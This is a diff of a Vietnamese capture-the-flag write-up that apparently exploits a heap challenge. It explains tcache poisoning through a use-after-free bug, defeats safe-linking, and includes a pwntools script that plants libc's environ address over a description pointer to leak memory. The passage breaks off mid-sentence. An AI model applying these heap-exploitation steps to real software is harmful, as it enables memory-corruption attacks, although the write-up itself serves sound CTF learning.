@@ -196,7 +196,11 @@ p.sendlineafter(b'Index:',str(9).encode())
 
 Lúc này đã có 2 chunk trong tcache bins và bug Use-After-Free. Có thể ghi đè lên con trỏ tới chunk sau bằng địa chỉ ta muốn đến.
 
-Khi edit `product[8]` để ghi đè fake chunk phải chú ý đến mã hóa safe-linking. Đồng thời thì ta bắt buộc phải ghi vào bins 0x100 (description) nữa nên đưa vào con trỏ hợp lệ tránh lỗi là tốt nhất.
+<img width="1815" height="536" alt="image" src="https://github.com/user-attachments/assets/5b42f7b3-0761-4bc8-901e-f19ae86d16a6" />
+
+Ta sẽ tạo ra chunk nằm ngay sau `product[8]` để ghi đè `description`.
+
+Khi edit để ghi đè fake chunk phải chú ý đến mã hóa safe-linking. Đồng thời thì ta bắt buộc phải ghi vào bins 0x100 (description) nữa nên đưa vào con trỏ hợp lệ tránh lỗi.
 
 - Script:
 ```py
@@ -217,13 +221,34 @@ p.sendafter(b'manufacturer:',b'B'*0x18)
 
 Ta đã tiết lập được fake chunk cho tcache bins 0x50 đến nơi ta có thể ghi đè con trỏ `description`.
 
-Và cũng tạo được 1 fake chunk cho bins 0x100 để tránh bị lỗi khi `malloc()`.
+Và cũng tạo được 1 địa chỉ hợp lệ cho bins 0x100 để tránh bị lỗi khi `malloc()`.
 
-Bây giờ tạo chunk đầu để đẩy fake chunk lên. Sau đó tạo chunk sau để tới fake chunk.
+Bây giờ malloc 2 lần để đẩy fake chunk vào `product[9]` để ghi đè `description`.
 
-<img width="1526" height="528" alt="image" src="https://github.com/user-attachments/assets/dfff9a5c-6613-44bb-8681-0f9fe123415d" />
+- Script:
+```py
+p.sendlineafter(b'choice:',b'1')        //lấy chunk đầu ra
+p.sendlineafter(b'Index:',str(0).encode())
+p.sendafter(b'name:',b'A'*0x20)
+p.sendlineafter(b'price:',str(0x10101010).encode())
+p.sendlineafter(b'score:',str(0x10101010).encode())
+p.sendafter(b'description:',b'A'*0x100)
+p.sendafter(b'manufacturer:',b'A'*0x18)
 
-`product[9]` bây giờ có thể ghi đè lên nội dung sau của `product[8]` gồm cả `description`.
+payload=b'A'*0x18
+payload+=p64(libc.sym['environ'])
+p.sendlineafter(b'choice:',b'1')        //fake chunk
+p.sendlineafter(b'Index:',str(9).encode())
+p.sendafter(b'name:',payload)
+p.sendlineafter(b'price:',str(0x10101010).encode())
+p.sendlineafter(b'score:',str(0x10101010).encode())
+p.sendafter(b'description:',b'A'*0x100)
+p.sendafter(b'manufacturer:',b'A'*0x8)
+```
+
+`product[9]` bây giờ có thể ghi đè `environ` lên `description` của `product[8]`.
+
+Bây giờ chỉ cần xuất nội dung của 
 
 
 
